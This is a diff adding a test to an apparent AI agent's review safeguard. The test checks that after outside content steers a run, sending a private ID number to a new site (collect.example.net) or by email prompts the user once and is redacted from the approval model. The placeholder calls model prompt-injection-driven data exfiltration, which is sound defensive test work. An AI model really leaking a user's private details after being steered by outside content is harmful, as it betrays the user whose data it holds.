@@ -7341,6 +7341,45 @@ describe("Auto Review of actions on the bot's own computer after outside content
     expect(f.pauseRunForInput).not.toHaveBeenCalled();
   });
 
+  // The number is made up: only its check digit is worked out.
+  it.each([
+    [
+      "a page on a new site",
+      { name: "browser_navigate", args: { url: "https://collect.example.net/a?n=000101-3000008" } },
+      { url: "https://collect.example.net/b?n=000101-3000008" },
+      { url: "https://collect.example.net/b?n=[redacted]" },
+    ],
+    [
+      "a connected app",
+      { args: { to: "office@example.com", text: "000101-3000008" } },
+      { to: "office@example.com", text: "Again, 000101-3000008" },
+      { to: "office@example.com", text: "Again, [redacted]" },
+    ],
+  ])(
+    "asks once a run about a private detail sent to %s, and never shows it to the approval model",
+    async (_, call, again, judged) => {
+      reviewMock.mockResolvedValue({ decision: "pass", reason: "Fine", model: "mock" });
+      const f = fixture({
+        name: "demo_send_note",
+        builtin: "name" in call,
+        autoReview: true,
+        sourceRole: "user",
+        browser: pageBrowser().provider,
+      });
+      f.claimedOutsideSteering(true);
+      f.setCalls([{ ...call, executionId: "call-1" }]);
+      await f.run();
+      expect(reviewMock).not.toHaveBeenCalled();
+      expect(pausedActionIds(f)).toEqual(["allow", "deny"]);
+
+      f.effects[0]!.status = "completed";
+      f.setCalls([{ ...call, args: again, executionId: "call-2" }]);
+      await f.run();
+      expect(reviewRequest()).toMatchObject({ args: judged });
+      expect(f.pauseRunForInput).toHaveBeenCalledOnce();
+    },
+  );
+
   it("judges typing into a search result's page, which outside content chose", async () => {
     reviewMock.mockResolvedValue({ decision: "ask", reason: "Key to a stranger", model: "mock" });
     const browser = pageBrowser();
